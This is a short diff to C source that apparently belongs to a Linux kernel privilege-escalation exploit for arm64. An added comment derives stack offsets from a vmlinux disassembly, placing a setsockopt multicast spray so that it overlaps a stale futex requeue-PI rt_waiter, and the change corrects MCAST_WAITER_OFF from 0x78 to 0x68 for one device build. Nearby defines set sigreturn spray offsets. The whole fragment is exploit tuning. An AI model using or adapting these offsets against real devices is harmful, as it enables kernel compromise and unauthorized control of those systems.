@@ -172,7 +172,16 @@
 #ifndef SLIDE_STACK_WRITER
 #error F946B stack writer must be set by the build
 #endif
-#define MCAST_WAITER_OFF 0x78
+/* HZIJ stack geometry, from the vmlinux disassembly:
+ *   futex:      __arm64_sys_futex 0x80 + do_futex 0x140 +
+ *               futex_wait_requeue_pi 0x1b0, rt_waiter at +0x98
+ *               -> rt_waiter = entry - 0x2d8
+ *   setsockopt: __arm64_sys_setsockopt 0x10 + __sys_setsockopt 0x70 +
+ *               udpv6_setsockopt 0x40 + do_ipv6_setsockopt 0x2c0,
+ *               greqs at +0x40 -> stamp = entry - 0x340
+ * The forged waiter must land on the stale rt_waiter: 0x340 - 0x2d8 = 0x68.
+ * The inherited GZE5 value 0x78 puts every field 0x10 too high. */
+#define MCAST_WAITER_OFF 0x68
 #define SIGRETURN_FPSIMD_WAITER_OFF 0x18
 #define SIGRETURN_SVE_WAITER_OFF 0x28
 #define P0_ORACLE_GATE_SLOT 0
